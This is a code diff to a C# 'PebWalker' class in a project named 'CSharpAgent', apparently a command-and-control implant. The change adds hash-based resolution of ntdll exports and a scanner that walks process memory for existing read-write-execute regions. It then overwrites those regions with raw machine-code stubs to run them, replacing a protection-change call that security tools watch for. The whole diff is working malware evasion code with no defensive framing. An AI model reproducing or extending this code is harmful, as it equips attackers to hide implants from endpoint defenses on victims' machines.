@@ -1,10 +1,14 @@
 using System;
 using System.Runtime.InteropServices;
+using System.Diagnostics;
 
 namespace CSharpAgent
 {
     internal class PebWalker
     {
+        private static IntPtr cachedNtdllBase;        
+        private static IntPtr cachedExecutableMemory; 
+
         public static IntPtr IntPtrAdd(IntPtr p0, int p1)
         {
             return new IntPtr((IntPtr.Size == 8 ? p0.ToInt64() : p0.ToInt32()) + p1);
@@ -24,10 +28,120 @@ namespace CSharpAgent
             return Marshal.GetDelegateForFunctionPointer(ptrExport, typeof(TDelegate)) as TDelegate;
         }
 
+        public static IntPtr ResolveFromModuleByHash(string moduleName, ulong exportHash)
+        {
+            IntPtr moduleBase = ResolveModuleFromPeb(moduleName);
+            return ResolveExportByHash(moduleBase, exportHash);
+        }
+
+        private static IntPtr ResolveFromProcessModules(string moduleName)
+        {
+            try
+            {
+                foreach (ProcessModule module in Process.GetCurrentProcess().Modules)
+                {
+                    if (string.Equals(module.ModuleName, moduleName, StringComparison.OrdinalIgnoreCase))
+                        return module.BaseAddress;
+                }
+            }
+            catch { }
+            return IntPtr.Zero;
+        }
+
+        private static NtQueryVirtualMemoryDelegate Query()
+        {
+            if (cachedNtdllBase == IntPtr.Zero)
+                cachedNtdllBase = ResolveFromProcessModules("ntdll.dll");
+            if (cachedNtdllBase == IntPtr.Zero)
+                return null;
+
+            IntPtr ptrExport = ResolveExportByHash(cachedNtdllBase, HashString("NtQueryVirtualMemory"));
+            if (ptrExport == IntPtr.Zero)
+                return null;
+
+            return Marshal.GetDelegateForFunctionPointer(ptrExport, typeof(NtQueryVirtualMemoryDelegate)) as NtQueryVirtualMemoryDelegate;
+        }
+
+        private static IntPtr FindExecutableMemory()
+        {
+            var query = Query();
+            if (query == null)
+                return IntPtr.Zero;
+            
+            if (cachedExecutableMemory != IntPtr.Zero && IsRwx(query, cachedExecutableMemory))
+                return cachedExecutableMemory;
+
+            cachedExecutableMemory = IntPtr.Zero;
+
+            IntPtr found = ScanForRwx(query);
+            if (found != IntPtr.Zero)
+                cachedExecutableMemory = found;
+
+            return cachedExecutableMemory;
+        }
+
+        private static bool IsRwx(NtQueryVirtualMemoryDelegate query, IntPtr address)
+        {
+            var info = new MEMORY_BASIC_INFORMATION();
+            uint returned;
+            if (query(new IntPtr(-1), address, 0, ref info,
+                (uint)Marshal.SizeOf(typeof(MEMORY_BASIC_INFORMATION)), out returned) != 0)
+                return false;
+            return IsRwxRegion(ref info);
+        }
+
+        private static bool IsRwxRegion(ref MEMORY_BASIC_INFORMATION info)
+        {
+            return info.State == 0x1000 &&           // MEM_COMMIT
+                   (info.Protect & 0xFF) == 0x40 &&  // PAGE_EXECUTE_READWRITE
+                   (info.Protect & 0x100) == 0;      // no PAGE_GUARD
+        }
+
+        private static IntPtr ScanForRwx(NtQueryVirtualMemoryDelegate query)
+        {
+            long userSpaceMax = IntPtr.Size == 8 ? 0x7FFFFFFFFFFF : 0x7FFFFFFF;
+            long addr = 0x10000; // lowest possible user-mode allocation
+
+            while (addr < userSpaceMax)
+            {
+                var info = new MEMORY_BASIC_INFORMATION();
+                uint returned;
+                var status = query(new IntPtr(-1), new IntPtr(addr), 0, ref info,
+                    (uint)Marshal.SizeOf(typeof(MEMORY_BASIC_INFORMATION)), out returned);
+                if (status != 0)
+                    break; // walked past the highest mapped region
+
+                if (IsRwxRegion(ref info) && info.Type != 0x1000000) // skip MEM_IMAGE
+                {
+                    return info.BaseAddress;
+                }
+
+                long next = info.BaseAddress.ToInt64() + info.RegionSize.ToInt64();
+                if (next <= addr)
+                    next = addr + 0x1000; 
+                addr = next;
+            }
+            return IntPtr.Zero;
+        }
+
+
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
         private delegate IntPtr GetTebDelegate();
 
-        public static IntPtr GetTebAddress(){
+        // for the TEB access, we need to execute code in this RWX memory
+        // rwx memory is found by the runtime scanner
+        public static IntPtr GetTebAddress()
+        {
+            IntPtr executableMemory = FindExecutableMemory();
+            if (executableMemory == IntPtr.Zero)
+                return IntPtr.Zero;
+
+            // passing the executable memory to the GetTeb function
+            return GetTeb(executableMemory);
+        }
+
+        public static IntPtr GetTeb(IntPtr executableMemory)
+        {
             var processorArch = Environment.GetEnvironmentVariable("PROCESSOR_ARCHITECTURE");
             byte[] asm;
             if (processorArch == "ARM64")
@@ -40,39 +154,25 @@ namespace CSharpAgent
                 // mov eax, dword ptr fs:[0x18]; ret
                 asm = new byte[] { 0x64, 0xA1, 0x18, 0, 0, 0, 0xC3 };
 
-            IntPtr ptr = Marshal.AllocHGlobal(asm.Length);
-            Marshal.Copy(asm, 0, ptr, asm.Length);
+            var getTeb = (GetTebDelegate)Marshal.GetDelegateForFunctionPointer(
+                executableMemory, typeof(GetTebDelegate));
 
-            uint oldProtect = 0;
-            bool success = false;
-
+            byte[] saved = new byte[asm.Length];
+            Marshal.Copy(executableMemory, saved, 0, asm.Length);
+            
+            IntPtr teb;
+            
             try
             {
-                success = NativeImports.ChangeMemoryProtection(ptr, (UIntPtr)asm.Length, 0x40, out oldProtect);
-                if (!success)
-                {
-                    Marshal.FreeHGlobal(ptr);
-                    return IntPtr.Zero;
-                }
-
-                if (processorArch == "ARM64")
-                {
-                    NativeImports.FlushInstructionCache(new IntPtr(-1), ptr, (UIntPtr)asm.Length);
-                }
-
-                var getTeb = (GetTebDelegate)Marshal.GetDelegateForFunctionPointer(ptr, typeof(GetTebDelegate));
-                IntPtr tebAddress = getTeb();
-
-                return tebAddress;
+                Marshal.Copy(asm, 0, executableMemory, asm.Length);
+                teb = getTeb();
             }
             finally
             {
-                if (success)
-                {
-                    NativeImports.ChangeMemoryProtection(ptr, (UIntPtr)asm.Length, oldProtect, out oldProtect);
-                }
-                Marshal.FreeHGlobal(ptr);
+                Marshal.Copy(saved, 0, executableMemory, asm.Length);
             }
+
+            return teb;
         }
 
         public static IntPtr GetPebAddress()
@@ -90,12 +190,6 @@ namespace CSharpAgent
             IntPtr pebAddress = GetPebAddress();
             if (pebAddress == IntPtr.Zero)
                 return IntPtr.Zero;
-
-            return ResolveModuleFromPeb(pebAddress, moduleName);
-        }
-
-        public static IntPtr ResolveModuleFromPeb(IntPtr pebAddress, string moduleName)
-        {
             int ldrOffset = IntPtr.Size == 8 ? 0x18 : 0x0C;
             IntPtr ldrPtr = Marshal.ReadIntPtr(IntPtrAdd(pebAddress, ldrOffset));
             if (ldrPtr == IntPtr.Zero) return IntPtr.Zero;
@@ -111,7 +205,6 @@ namespace CSharpAgent
 
                 int dllBaseOffset = IntPtr.Size == 8 ? 0x30 : 0x18;
                 IntPtr dllBase = Marshal.ReadIntPtr(IntPtrAdd(entryBase, dllBaseOffset));
-                
                 int lengthOffset = IntPtr.Size == 8 ? 0x58 : 0x2C;
                 ushort nameLen = (ushort)Marshal.ReadInt16(IntPtrAdd(entryBase, lengthOffset));
 
@@ -207,12 +300,6 @@ namespace CSharpAgent
             }
 
             return IntPtr.Zero;
-        }
-
-        public static IntPtr ResolveFromModuleByHash(string moduleName, ulong exportHash)
-        {
-            IntPtr moduleBase = ResolveModuleFromPeb(moduleName);
-            return ResolveExportByHash(moduleBase, exportHash);
         }
 
         public static uint HashString(string str)
